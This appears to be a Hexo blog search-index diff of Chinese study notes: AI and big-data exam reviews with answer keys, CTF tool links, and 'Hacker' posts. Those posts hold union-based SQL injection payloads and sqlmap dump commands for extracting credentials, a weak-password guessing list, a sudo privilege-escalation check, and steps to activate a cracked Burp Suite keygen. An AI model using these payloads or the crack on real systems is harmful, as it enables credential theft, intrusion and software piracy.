+修改完成，本地运行 hexo s 测试成功即可上传部署到 Gitee 然后点击更新即可。
+解决hexo博客网页无法使用图片问题
+
+
+1  2  3  4  5  6
+npm install hexo-asset-image –save    # 安装hexo插件  # 这里还要注意修改_config.yml中的一个点  ……  post_asset_folder: true  ……  hexo new test        # 生成新的网页
+
+
+
+位置在 test&#x2F;source&#x2F;_posts下，会同时生成test目录和test.md 网页，将需要的图片放置到test目录下，test.md就可以正常解析了，注意：要在图片路径直接写成同目录下即可。
+
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>人工智能</title>
+    <url>/2023/08/05/45890/</url>
+    <content><![CDATA[人工智能理论资料
+1.1956年正式提出人工智能这个术语。
+2.人工智能的定义：人工智能是一门研究如何构造智能机器（智能计算机）或智能系统，使它能模拟、延伸、扩展人类智能的学科。
+3.人工智能研究的基本内容：
+知识表示 
+机器感知 
+机器思维
+机器学习
+4.人工智能的主要研究领域：
+自动定理证明 
+博弈
+模式识别
+机器视觉
+自然语言理解
+智能信息检索
+数据挖掘与知识发现
+专家系统（4-5个即可）
+6.（可能简答）什么是人工智能？它有哪些特点？
+人工智能是一门研究如何构造智能机器（智能计算机）或智能系统，使它能模拟、延伸、扩展人类智能的学科。
+特点：具有感知能力
+具有记忆与思维能力
+具有学习能力
+具有行为能力
+第二章（出大题 综合题）
+1知识表示的方法
+（1）一阶谓词逻辑表示法
+（2）产生式表示法
+（3）框架表示法
+（4）语义网络表示法
+（5）状态空间表示法
+2.一阶谓词逻辑表示法（重点看 课本25页）
+3.一阶谓词逻辑知识表示方法的一般步骤（掌握）课本32页例2.1
+（1）定义谓词及个体，确定每个谓词及个体的确切定义
+（2）根据要表达的事物或概念，为谓词中的变元赋以特定的值
+（3）根据语义用适当的连接符号将各个谓词连接起来，形成谓词公式
+重点题目（课本47页2.1）
+设有下列语句，请用相关的谓词公式把他们表示出来：
+（1）有的人喜欢梅花，有的人喜欢菊花，有的人既喜欢梅花又喜欢菊花。
+（2）他每天下午都去玩足球。
+（3）所有人都有饭吃。
+（4）喜欢玩篮球的人必喜欢玩排球。
+（5）要想出国留学，必须通过外语考试。**
+第三章（考大题 鲁滨逊归结原理）（课本64页）
+掌握课本68 69页3.9和3.10 答案过程必须要画归结树
+3.9某公司招聘工作人员，A,B,C**三人应试，经面试后公司表示如下想法：
+（1）三人中至少录取一人
+（2）如果录取A而不录取B，则一定录取C
+（3）如果录取B,则一定录取C。
+求证：公司一定录取C。
+3.10已知如下信息。
+规则1：任何人的兄弟不是女性。
+规则2：任何人的姐妹必是女性。
+事实：Marry是Bill的姐妹。
+求证：Marry不是Tom的兄弟。
+第四章（考大题）
+1.可信度方法 公式必须记住（课本80页）
+公式 4.3 CF(H)&#x3D;CF(H,E) Xmax{0,CF(E)}
+公式4.4 课本82页
+掌握例题4.1 课本82页
+4.1 设有如下一组知识：
+r1: IF  E1   THEN   H   (0.8)
+r2: IF  E2   THEN   H   (0.6)
+r3: IF  E3   THEN   H   (-0.5)
+r4: IF  E4   AND   (E5   OR   E6)    THEN    E1   (0.7)
+r5: IF  E7   AND   E8   THEN    E3   (0.9)
+*已知：CF(E2)&#x3D;0.8,CF(E4)&#x3D;0.5,CF(E5)&#x3D;0.6,CF(E6)&#x3D;0.7,CF(E7)&#x3D;0.6,CF(E8)&#x3D;0.9***。求CF(H)
+2.     模糊推理方法和随机推理方法的区别（看课本90页）
+在模糊逻辑中，给集合中每一个元素赋予一个介于0或1之间的实数，描述其属于一个集合的程度，该实数称为元素属于一个集合的隶属度。集合中所有元素的隶属度全体构成集合的隶属函数。
+（章节思考题）
+1.什么是不确定性推理？有哪几类不确定性推理方法？不确定性推理中需要解决的基本问题有哪些？
+不确定性推理是从不确定性的初始证据出发，通过运用不确定性的知识，最终推出具有一定程度的不确定性但却合理或者近乎合理的结论的思维过程。
+分类：
+（1）知识的不确定性
+（2）证据的不确定性
+基本问题：
+（1）知识与证据不确定性的表示与度量
+（2）不确定性匹配算法及阈值
+（3）组合证据不确定性的算法
+（4）不确定性的传递算法
+（5）结论不确定性的合成
+4.2什么是可信度？由可信度因子CF(H,E)**的定义说明它的含义。
+定义：根据经验对一个事物或现象为真的相信程度称为可信度
+解释：CF（H,E）实际上就是在前提条件对应的证据为真时结论H的可信度。
+4.7什么是模糊性？它与随机性有什么区别？试举出几个日常生活中的模糊概念**。
+所谓模糊，是指边界不清楚，既在质上没有确切的含义，在量上没有明确的界限，这种边界不清的模糊概念，不是由于人的主观认识达不到客观实际造成的，而是事物一种客观属性，是事物的差异之间存在着中间过渡过程的结果。
+区别：随机性与必然性相对。指事件本身的定义是确定的，但事件是否发生不确定。
+模糊性与精确性相对。指对事件本身的认知不确定。
+随机性：是偶然性的一种形式，是介于必然事件不可能事件之间的现象和过程，具有某一概率的事件集合中的各个事件所表现出来的不确定性。
+日常生活中的模糊概念：老人、早晨、上午、傍晚、下午。
+4.8模糊推理的一般过程是什么？**
+（1）比较输入变量和隶属函数从而获得每个语言标识的隶属值——模糊化。
+（2）对初始部分的隶属函数作并运算（通常是乘或最小化），得到每个规则的激活权。
+（3）依赖于激活权产生每一个规则的有效结果（模糊或清晰）。
+（4）叠加所有有效的结果产生一个明确的输出—–去模糊化。
+例题4.1 4.2（课本102页）
+4.1设有如下一组推理规则
+r1: IF  E1   THEN   E2   (0.6)
+r2: IF  E2   AND   E3    THEN    E4   (0.8)
+r3: IF  E4   THEN   H   (0.7)
+r4: IF  E5   THEN   H  (0.9)
+且已知CF(E1)&#x3D;0.5,CF(E3)&#x3D;0.6,CF(E5)&#x3D;0.4,结论H的初始可信度一无所知。求CF(H)为多少？
+4.2已知规则可信度为
+r1: IF  E1   THEN   H1   (0.7)
+r2: IF  E2   THEN   H1   (0.6)
+r3: IF  E3   THEN   H1   (0.4)
+r4: IF  (H1  AND E4)   THEN    H2   (0.2)
+证据可信度为：CF(E1)&#x3D;CF(E2)&#x3D;CF(E3)&#x3D;CF(E4)&#x3D;0.5,H1的初始可信度一无所知，H2的初始可信度CF0(H2)&#x3D;0.3,计算结论H2的可信度CF(H2)。
+第五章
+**1.**会区分盲目搜索和启发式搜索
+盲目搜索是指在对特定问题不具有任何有关信息的条件下，按固定的步骤（依次或随机调用操作算子）进行的搜索，它能快速地调用一个操作算子
+启发式搜索则是考虑特定问题领域可应用的知识，动态地确定调用操作算子的步骤，优先选择较合适的操作算子，尽量减少不必要的搜索，以求尽快地到达结束状态，提高搜索效率。
+**2.**盲目的图搜索策略包括
+回溯策略
+宽度优先搜索策略（积木问题）
+广度优先搜索策略（卒子穿阵）
+思考题（简答）
+5.2****什么是启发式搜索？什么是启发信息？
+启发式搜索则是考虑特定问题领域可应用的知识，动态地确定调用操作算子的步骤，优先选择较合适的操作算子，尽量减少不必要的搜索，以求尽快地到达结束状态，提高搜索效率。
+启发信息：在具体求解中，能够利用与该问题有关的信息来简化搜索过程，称此类信息为启发信息，而称这种利用启发信息的搜索过程为启发式搜索。
+5.3什么是盲目搜索？主要有几种盲目搜索策略？
+定义：盲目搜索是在不具有对特定问题的任何有关信息的条件下，按固定的步骤（依次或随机调用操作算子）进行的搜索。
+回溯策略 宽度优先搜索策略 广度优先搜索策略
+5.7宽度优先搜索策略与深度优先搜索有何不同？分析深度和宽度优先的优缺点。在什么情况下宽度优先搜索策略优于深度优先搜索策略？在何种情况下，深度优先搜索策略优于宽度优先搜索策略？
+宽度优先搜索策略是由S0生成新状态，然后依次扩展这些状态，再生成新状态，该层扩展完之后，在进入下一层，如此一层一层的扩展下去，直到搜索到目的状态（如果目的状态存在）
+优点：总能找到最好的解。
+缺点：当图的分支太多，即状态的后裔数的平均值较大，这种组合爆炸就会使算法耗尽资源，从而在可利用的空间找不到解。
+优点：深度优先搜索策略能尽快的深入下去，深度优先搜索在搜索有大量分支的状态空间时有相当高的效率，它不需要把某一层上的所有结点都进行扩展。
+缺点：深度优先搜索会在搜索的深处“迷失方向”，找不到通向目的的更短路径或陷入一个不通往目的的无限长的路径中。
+当寻找最短路径时应使用宽度优先搜索策略，如果已知解题路径很长时，应使用深度优先搜索策略。
+第六章
+1.课本156页 粒子群优化算法流程图
+2.粒子群优化算法（重点）
+第七章
+1.专家系统的定义
+专家系统是一种智能的计算机程序，它运用知识和推理来解决只有专家才能解决的复杂问题
+2.专家系统的特点
+（1）具有专家水平的专业知识
+（2）能进行有效的推理
+（3）具有启发性
+（4）具有灵活性
+（5）具有透明性
+（6）具有交互性
+3.专家系统的核心是知识库和推理机
+拔高题（课上补充）
+1.  KNN算法（有监督学习中的分类算法）
+原理：当预测一个新的值x的时候，根据它的距离最近的K个点是什么类别来判断x属于哪个类别。
+优点：简单易用，模型训练时间快，预测效果好，对异常值不敏感。
+2.  K-means算法（无监督学习中的聚类算法）
+原理：将相似的样本自动归到一个类别中。假定给定数据样本X,包含了n个对象X&#x3D;{X1,X2,X3,…,Xn},其中每个对象都有M个维度的属性。该算法的目标是将n个对象依据对象间的相似聚集到指定的k个类簇中，每个对象属于且仅属于一个其到类簇中心距离最小的类簇中。
+优点：理解容易，聚类效果不错，处理大数据集的时候，该算法可以保证较好的伸缩性和高效率，当簇近似高斯分布时，效果非常不错。
+缺点：K值的选取对结果影响较大，对初始簇中心点是敏感的，离群点对模型影响较大。
+3.   支持向量机算法
+支持向量机是找到一个超平面将数据划分为一类与其他类的一种二类分类模型。
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>Sql注入</title>
+    <url>/2021/02/13/48386/</url>
+    <content><![CDATA[Svstem user()系统用户名user()用户名
+current_user()当前用户名session_user()连接数据库的用户名database()数据库名version()数据库版本@@datadir数据库路径@basedir数据库安装路径@version comoile os操作系统count()返回执行结果数量
+使用?id&#x3D;’ union select ‘null’,’null’,’null’,’null# 判断列数，发现有四列
+4、查看回显位置：?id&#x3D;’ union select ‘1’,’2’,’3’,’4
+5、?id&#x3D;’ union select ‘1’,database(),user(),’4
+查询表：?id&#x3D;’ union select 1,group_concat(table_name),3,4 from information_schema.tables where table_schema&#x3D;database() and ‘1’&#x3D;’1
+7、查询字段：?id&#x3D;’ union select 1,group_concat(column_name),3,4 from information_schema.columns where table_name&#x3D;’stormgroup_member’ and ‘1’&#x3D;’1
+8、查询字段值?id&#x3D;’ union select 1,group_concat(name，password),3,4 from stormgroup_member where ‘1’&#x3D;’1#
+?id&#x3D;’ union select 1,@@datadir,2–+查询根目录
+order by 4 –­­+判断有多少列
+union select 1,2,3 ­­–+判断数据显示点
+union select 1,user(),database()–+­显示出登录用户和数据库名
+union select 1,(select group_concat(table_name) from information_schema.tables where table_schema &#x3D; ‘security’ ),3 –+ 查看数据库有哪些表
+union select 1,(select group_concat(column_name) from information_schema.columns where table_schema &#x3D; ‘security’ and table_name&#x3D;’users’ ),3 –+ 查看对应表有哪些列
+Unionselect1,(selectgroup_concat(concat_ws(0x7e,username,password))from users),3–+ 查看账号密码信息
+union注入过程：
+1.order by确定列数2.观察页面返回，选取可以显示数据的位置，进行下一步的注入3.读库信息4.读表信息5.读字段6.读数据
+sqlmap:
+-u “url”判断是否为注入点,查看服务器系统
+-u “url” –is-dba 当前用户是否为管理员权限
+-u “url” –dbs 列出所有数据库
+-u “url” –current-db 当前数据库
+-u “url” –current-user 当前用户 –users 所有用户
+-u “url” –tables -D 数据库名
+-u “url” –columns -T 表名 -D 数据库名
+-u “url” –dump -C 列名 -T 表名 -D 数据库名
+–is-dba
+注：group_concat()
+1、功能：将group by产生的同一个分组中的值连接起来，返回一个字符串结果。
+2、语法：group_concat( [distinct] 要连接的字段 [order by 排序字段 asc&#x2F;desc ] [separator ‘分隔符’] )
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>JAVA+BurpSuitePro</title>
+    <url>/2021/01/06/55602/</url>
+    <content><![CDATA[先从吾爱破解论坛下载工具：https://down.52pojie.cn/Tools/Network_Analyzer/Burp_Suite_Pro_v1.7.37_Loader_Keygen.zip 工具运行需要Java环境，请自行安装，此处不赘述。解压完后双击keygen |
+ 
+填一下License Text(随意)，然后点击Run即可启动BurpSuite的主程序 |
+ 
+将keygen中得到的License复制粘贴到这里然后点击Next |
+ 
+ 点击这个后出现下一个界面 |
+  点击Copy request，复制完成之后，将字符串粘贴到keygen的Activation Request框里，然后Activation Response框里就有了结果，如下  复制完后，将字符串粘贴到BurpSuite剩下的那个框里，如图 |
+  再点击Next显示激活成功 |
+ 我们启动看一下过期时间 |
+  激活之后，不能通过双击BurpSuite主程序来启动，否则启动之后还是需要输入key，两个文件必须放在一个目录下，启动方式有两种 |
+通过 keygen 上的 run 按钮来启动 |
+ 在文件目录下执行java -Xbootclasspath/p:burp-loader-keygen.jar -jar burpsuite_pro_v1.7.31.jar来启动.为了方便，可以将命令保存为一个bat |
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>弱口令Top100</title>
+    <url>/2021/09/05/57623/</url>
+    <content><![CDATA[123456  
+
+a123456a123456.123456a123456a.123456abc123456abc.abc123456abc123456.woaini1314woaini1314.qq123456qq123456.woaini520woaini520.woaini123woaini123.woaini521woaini521.qazwsxqazwsx.1qaz2wsx1qaz2wsx.1q2w3e4r1q2w3e4r.1q2w3e4r5t1q2w3e4r5t.1q2w3e1q2w3e.qwertyuiopqwertyuiop.zxcvbnmzxcvbnm.123456a123456123456a5201314111111woaini1314qq1234561231230000001qaz2wsx1q2w3e4rqwe1237758521123qwea123123123456aawoaini520woaini1002001314520woaini123123321q123456123456789123456789a5211314asd123a123456789z123456asd123456a5201314aa123456zhang123aptx4869123123a1q2w3e4r5t1qazxsw25201314a1q2w3eaini131431415926q1w2e3r4123456qqwoaini5211234qwera111111520520iloveyouabc123110110111111a123456abcw1234567758258123qweasd159753qwer1234a000000qq123123zxc123123654abc123456123456qqq520131412345678000000a456852as1234561314521112233521521qazwsx123zxc123456abcd1234asdasd666666love1314QAZ123aaa123q1w2e3aaaaaaa1233211230001111111112qwaszx5845201314s123456nihao123caonima123zxcvbnm123wang1231593571A2B3C4Dasdasd1235845207539511472581123581321110120qq1314520
+
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>CVE-2021-3156 sudo提权漏洞</title>
+    <url>/2021/09/06/52578/</url>
+    <content><![CDATA[开源poc：https://github.com/blasty/CVE-2021-3156.git
+影响版本：
+
+
+
+1  2
+Sudo 1.8.2 – 1.8.31p2  Sudo 1.9.0 – 1.9.5p1
+
+
+
+不受影响版本：
+
+
+
+1
+sudo &#x3D;&gt;1.9.5p2
+
+
+
+可用 sudo –version查看版本
+
+判断方式：sudoedit -s &#x2F; sudoedit开头报错表示存在CVE-2021-3156漏洞
+下载解压
+
+查看可用版本
+
+根据自己靶机系统运行
+
+获得sudo权限
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>大数据复习</title>
+    <url>/2023/08/05/61041/</url>
+    <content><![CDATA[简答题:
+1.Hadoop安装步骤。
+2.列举大数据在各个领域的应用。
+金融：大数据可以用于风险评估、欺诈检测、客户推荐等。医疗：大数据可以用于疾病预测、药物开发、健康监测等。零售：大数据可以用于销售预测、客户购买行为分析、价格优化等。制造业：大数据可以用于生产过程监测、质量控制、资源优化等。教育：大数据可以用于学习分析、教学内容优化、学习成绩预测等。
+3.Hadoop体系结构的Hbase与其他组件的关系。
+Hadoop是一个大数据处理框架，它包含若干个组件，其中HBase是一个开源的分布式数据库，主要用于存储和管理海量的结构化和非结构化的数据。HBase是Hadoop体系结构的一个组件，主要用于存储和管理海量的结构化和非结构化的数据。它可以通过HDFS来存储数据，并使用Hadoop MapReduce来进行数据处理。
+4.Hbase与传统数据库的区别。
+架构不同：HBase采用分布式架构，可以横向扩展，而传统数据库通常采用单机或主从架构，难以横向扩展。存储类型不同：HBase采用列存储模型，可以存储海量的结构化和非结构化的数据，而传统数据库通常采用行存储模型，只能存储结构化的数据。数据模型不同：HBase采用键值对的数据模型，支持快速随机访问，而传统数据库通常采用关系型数据模型，支持关系型查询。查询能力不同：HBase支持快速随机访问和批量读写，但不支持关系型查询，而传统数据库支持关系型查询，但不支持快速随机访问和批量读写。可用性不同：HBase支持数据的高可用性，即使某个节点出现故障也不会影响整体的可用性，而传统数据库不支持
+5.简述云计算，大数据，物联网三者关系。
+云计算可以为大数据的处理和分析提供强大的计算能力和存储空间，同时也可以通过云端的服务来提供大数据分析工具；云计算可以为物联网提供远程访问和管理的能力，同时也可以为物联网设备提供云端的存储和计算资源。
+6.NoSQL与关系型数据库的区别。
+数据模型不同：NoSQL数据库采用非关系型的数据模型，如文档型、键值型、图型等，而关系型数据库采用关系型的数据模型。数据存储方式不同：NoSQL数据库通常采用列存储或文档型存储，而关系型数据库通常采用行存储。数据一致性不同：NoSQL数据库通常不支持事务和多版本并发控制，因此数据一致性较弱，而关系型数据库支持事务和多版本并发控制，因此数据一致性较强。查询能力不同：NoSQL数据库通常不支持关系型查询，而关系型数据库支持关系型查询。可扩展性不同：NoSQL通常采用分布式架构，可以横向扩展，而关系型数据库通常采用单机或主从架构，难以横向扩展。
+7.Streaming与Storm的区别及Spark Streaming的优点。
+区别：架构不同：Streaming是一种流式数据处理技术，Storm是一种分布式流式计算框架，Spark Streaming是Apache Spark的一个模块。功能不同：Streaming仅支持流式数据处理，Storm支持流式数据处理和分析，Spark Streaming既支持流式数据处理，也支持批处理。性能不同：Storm的处理速度较快，但有时会出现数据丢失的情况，Spark Streaming的处理速度略慢，但更稳定，不会出现数据丢失的情况。优点：高吞吐量：Spark Streaming可以处理每秒钟数千至数百万条的数据流，具有高吞吐量的优势。容错性强：Spark Streaming支持数据的容错和恢复，可以保证数据的可靠性。易于开发和部署：Spark Streaming提供了丰富的API和开发工具，易于开发和部署。可扩展性好：Spark Streaming支持分布式计算，可以通过增加节点来扩展系统的处理能力。可以与多种数据源集成：Spark Streaming可以与Kafka、Flume、Twitter、Socket等多种数据源集成，方便对数据流进行处理。
+8.NameNode与DataNode的含义和作用。
+NameNode是HDFS的主节点，负责管理文件系统的命名空间和实际的文件块的映射关系。它负责维护文件系统的元数据信息，包括文件名、文件所属目录、文件块分布情况等。NameNode还负责调度文件的读写操作，并记录文件的访问日志。DataNode是HDFS的工作节点，负责存储实际的文件块数据。每个DataNode都有自己的存储空间，负责存储和维护文件块。当用户的读写请求到达NameNode时，NameNode会调度相应的DataNode处理请求。
+9.简述MapReduce四大体系结构以及每个结构的作用。
+JobTracker：负责调度MapReduce作业的执行，监控作业的进度和状态，并在必要时重新调度作业。TaskTracker：负责执行由JobTracker调度的MapReduce任务，并向JobTracker汇报任务的执行进度和状态。InputFormat：负责将输入数据分片，并提供给Map函数处理。OutputFormat：负责将Map函数处理后的结果合并输出。
+10.NOSQL数据库的种类和特点。
+键值存储数据库：采用键值对的数据模型，适用于存储简单的数据。文档数据库：采用文档的数据模型，适用于存储结构化和非结构化的数据。列存储数据库：适用于海量数据的快速随机访问。图结构存储：用于社交网络。面向对象数据库：这类数据库以对象的形式存储数据，适用于面向对象编程的应用场景。NOSQL数据库具有高可扩展性、高可用性、高性能等特点
+11.       Spark运行架构的特点
+分布式内存计算：Spark可以将数据加载到内存中进行处理，具有较高的计算效率。支持多种编程语言：Spark支持Java、Scala、Python等多种编程语言，方便开发人员使用。支持流式计算和批处理：Spark支持流式计算和批处理两种模式，能够满足不同的数据处理需求。支持多种存储系统：Spark可以与多种存储系统集成。可扩展性强：Spark支持分布式计算，可以通过增加节点来扩展计算能力。支持容错：Spark支持数据的容错和恢复，可以保证数据的可靠性。
+应用题:
+1.作业:词频统计实验
+MapReduce对词频统计的过程
+画出SQL查询并转换成作业的过程
+2.YARN架构的设计思路，三个组件功能
+
+【单选题】 (5分)下列说法正确的是A. HDFS HA可用性不好B. 第二名称节点无法解决单点故障问题C. 第二名称节点是热备份D. HDFS HA提供高可用性，可以实现可扩展性、系统性能和隔离性参考答案 D
+
+【单选题】 (5分)HDFS Federation设计不能解决“单名称节点”存在的哪个问题:A. 单点故障问题B. 良好的隔离性C. 性能更高效D. HDFS集群扩展性参考答案 A
+
+【单选题】 (5分)下列关于MapReduce工作流程，哪个描述是正确的？A. 所有的数据交换都是通过MapReduce框架自身去实现的B. 不同的Map任务之间会进行通信C. 不同的Reduce任务之间可以发生信息交换D. 用户可以显式地从一台机器向另一台机器发送消息参考答案 A
+
+【单选题】 (5分)下列说法错误的是A. Hadoop MapReduce是MapReduce的开源实现，后者比前者使用门槛低很多B. MapReduce采用非共享式架构，容错性好C. MapReduce主要用于批处理、实时、计算密集型应用D. MapReduce采用“ 分而治之”策略参考答案 C
+
+【单选题】 (5分)第 1 页 共 5 页大数据原理与应用 导出时间:2022&#x2F;12&#x2F;21执行启动Hadoop指令后，使用哪个命令可以判断Hadoop是否启动成功A. jpsB. putC. abcD. gpa参考答案 A
+
+【单选题】 (5分)关于文档数据库的说法，下列哪一项是错误的A. 数据时规则的B. 性能好（高并发）C. 缺乏统一的查询语法D. 复杂性低参考答案 A
+
+【单选题】 (5分)下列哪个不属于YARN体系结构中ResourceManager的功能A. 处理客户端请求B. 监控NodeManagerC. 资源分配与调度D. 处理来自Application Master的命令参考答案 D
+
+【单选题】 (5分)在Hadoop项目结构中，HDFS指的是（ ）A. 分布式文件系统B. 分布式并行编程模型C. 资源管理和调度器D. Hadoop上的数据仓库参考答案 A
+
+【单选题】 (5分)在HBase中，关于数据操作的描述，下列哪一项是错误的？A. HBase采用了更加简单的数据模型，它把数据存储为未经解释的字符串B. HBase操作不存在复杂的表与表之间的关系C. HBase不支持修改操作D. HBase在设计上就避免了复杂的表和表之间的关系参考答案 C
+
+【单选题】 (5分)在Linux中启动Hbase的指令为A. start-hbase.siteB. start-hbase.dfC. start-hbase.shD. start-hbase.html参考答案 C
+
+【单选题】 (5分)下列关于Map和Reduce函数的描述，哪个是错误的A. Map将小数据集进一步解析成一批对，输入Map函数中进行处理B. Map每一个输入的会输出一批。是计算的中间结果C. Reduce输入的中间结果中的List(v 2 )表示是一批属于不同k 2 的valueD. Reduce输入的中间结果中的List(v 2 )表示是一批属于同一个k 2 的value参考答案 C
+
+【单选题】 (5分)MapReduce1.0的体系结构中，JobTracker是主要任务是什么？A. 负责资源监控和作业调度，监控所有TaskTracker与Job的健康状况B. 使用“slot”等量划分本节点上的资源量（CPU、内存等）C. 会周期性地通过“心跳”将本节点上资源的使用情况和任务的运行进度汇报给TaskTrackerD. 会跟踪任务的执行进度、资源使用量等信息，并将这些信息告诉任务（Task）参考答案 A
+
+【单选题】 (5分)列关于MapReduce的说法，哪个描述是错误的A. MapReduce具有广泛的应用，比如关系代数运算、分组与聚合运算等B. MapReduce将复杂的、运行于大规模集群上的并行计算过程高度地抽象到了两个函数C. 编程人员在不会分布式并行编程的情况下，也可以很容易将自己的程序运行在分布式系统上，完成海量数据集的计算D. 不同的Map任务之间可以进行通信参考答案 D
+
+【单选题】 (5分)下列传统并行计算框架，说法错误的是哪一项？A. 刀片服务器、高速网、SAN，价格贵，扩展性差上B. 共享式(共享内存&#x2F;共享存储)，容错性好C. 编程难度高D. 实时、细粒度计算、计算密集型参考答案 B
+
+【单选题】 (5分)下列关于BigTable的描述，错误的是（）A. 爬虫持续不断地抓取新页面，这些页面每隔一段时间地存储到BigTable里B. BigTable是一个分布式存储系统C. BigTable起初用于解决典型的互联网搜索问题D. 网络搜索应用查询建立好的索引，从BigTable得到网页参考答案 A
+
+【单选题】 (5分)下列关于MapReduce模型的描述，错误的是哪一项？A. MapReduce采用“ 分而治之”策略B. MapReduce设计的一个理念就是“ 计算向数据靠拢”C. MapReduce框架采用了Master&#x2F;Slave架构D. MapReduce应用程序只能用Java来写参考答案 D
+
+【单选题】 (5分)下面哪一项不是MapReduce体系结构主要部分？A. ClientB. JobTrackerC. TaskTracker以及TaskD. Job参考答案 A
+
+【单选题】 (5分)在Hadoop项目结构中，MapReduce指的是什么A. 分布式并行编程模型B. 流计算框架C. Hadoop上的工作流管理系统D. 提供分布式协调一致性服务参考答案 A
+
+【单选题】 (5分)Linux中，修改某文件权限的指令为A. deleteB. chanceC. changeD. chmond参考答案 D
+
+【单选题】 (5分)在Hadoop中新建一个目录的指令为A. createB. openC. mkdirD. newfile参考答案 C
+第2部分 多选题
+【多选题】 (10分)下列哪些是Hadoop1.0存在的问题：A. 执行迭代操作效率低B. 抽象层次低C. 开发者自己管理作业之间的依赖关系D. 表达能力有限参考答案 A,B,C,D
+
+【多选题】 (10分)对新一代资源管理调度框架YARN的理解正确的是:A. YARN既是资源管理调度框架，也是一个计算框架B. YARN可以实现“一个集群多个框架”，即在一个集群上部署一个统一的资源调度管理框架C. YARN的体系结构包含三个组件：ResourceManager，NodeManager，ApplicationMasterD. MapReduce2.0是运行在YARN之上的计算框架，由YARN来为MapReduce提供资源管理调度服务参考答案 B,C,D
+
+【多选题】 (10分):下列对Hadoop各组件的理解正确的是A. Kafka：分布式发布订阅消息系统B. Tez：支持DAG作业的计算框架C. Pig：处理大规模数据的脚本语言D. Oozie:工作流和协作服务引擎参考答案 A,B,C,D
+
+【多选题】 (10分)对于MapReduce 而言，其处理单位是split。split 是一个逻辑概念，它包含哪些元数据信息A. 数据起始位置B. 数据长度C. 数据所在节点D. 数据大小参考答案 A,B
+
+【多选题】 (10分)下列关于MapReduce的体系结构的描述，说法正确的有A. 用户编写的MapReduce程序通过Client提交到JobTracker端B. JobTracker负责资源监控和作业调度C. TaskTracker监控所有TaskTracker与Job的健康状况D. TaskTracker 使用“slot”等量划分本节点上的资源量（CPU、内存等)参考答案 A,B
+
+
+]]></content>
+      <categories>
+        <category>Computer</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>BurpSuite+Clash</title>
+    <url>/2021/09/05/61577/</url>
+    <content><![CDATA[Burpsuite上层代理功能：
+Project Opitons选项下的Connections子选项，勾选Upstream Proxy Server这个板块
+“Add”添加代理，这里Destination host是要指定使用代理ip的主机，输入*代表对所有主机使用代理
+Proxy host是代理ip，这里我是以clash举例子，所以我写clash的本地IP，如果是其他的HTTP代理ip，就直接填写到这里，
+Proxy port就是端口，clash的本地端口是7890,所以我这里写7890，其他HTTP代理ip的端口是啥，就写啥，最后一个选项，选择无就好，点击OK
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>CTF常用在线工具</title>
+    <url>/2021/01/30/64965/</url>
+    <content><![CDATA[http://ctf.ssleye.com/
+https://tool.lu/
+栅栏密码：
+栅栏密码在线加密解密 - 千千秀字
+ook在线加密解密：
+Brainfuck&#x2F;Ook! Obfuscation&#x2F;Encoding [splitbrain.org]
+博多码（Baudot code）- 古老的 5bit 编码
+Baudot Code, Baudot-Murray Code (online tool) | Boxentriq
+波利比奥斯方阵密码加密&#x2F;解密(棋盘）波利比奥斯方阵密码加密&#x2F;解密 - 一个工具箱 - 好用的在线工具都在这里！
+
+希尔（hill）在线加密解密
+希尔密码加密&#x2F;解密 - 一个工具箱 - 好用的在线工具都在这里！
+在线文字转拼音：
+https://pinyin.supfree.net/
+天干地支对照表：http://114.xixik.com/chinese-era/
+维吉尼亚密码：
+明文：ATTACKATDAWN
+密钥：LEMONLEMONLE
+密文：LXFOPVEFRNHR
+a的l行是l，如此可得密文，解密的话只需要找L斜着的一排里哪一列为L，那个位置的排就是明文
+也可以使用在线工具，密文与密钥得到明文
+
+新佛加密解密：新约佛论禅&#x2F;佛曰加密 - PcMoe!
+和熊论道：与熊论道&#x2F;熊曰加密 - PcMoe!
+旧，和佛论禅：http://www.keyfc.net/bbs/tools/tudoucode.aspx
+[-&gt;+.&lt;]和okk！解密：Brainfuck&#x2F;Text&#x2F;Ook! obfuscator - deobfuscator. Decode and encode online.http://ctf.ssleye.com/
+https://tool.lu/
+栅栏密码：
+栅栏密码在线加密解密 - 千千秀字
+ook在线加密解密：
+Brainfuck&#x2F;Ook! Obfuscation&#x2F;Encoding [splitbrain.org]
+博多码（Baudot code）- 古老的 5bit 编码
+Baudot Code, Baudot-Murray Code (online tool) | Boxentriq
+]]></content>
+      <categories>
+        <category>Hacker</category>
+      </categories>
+  </entry>
+  <entry>
+    <title>复活吧！我的Blog</title>
+    <url>/2023/08/03/7215/</url>
+    <content><![CDATA[因为各种事情加上密钥丢失，导致停更最近无事，翻新了一下一切随缘
+]]></content>
+      <categories>
+        <category>Notes</category>
+      </categories>
+  </entry>
+</search>
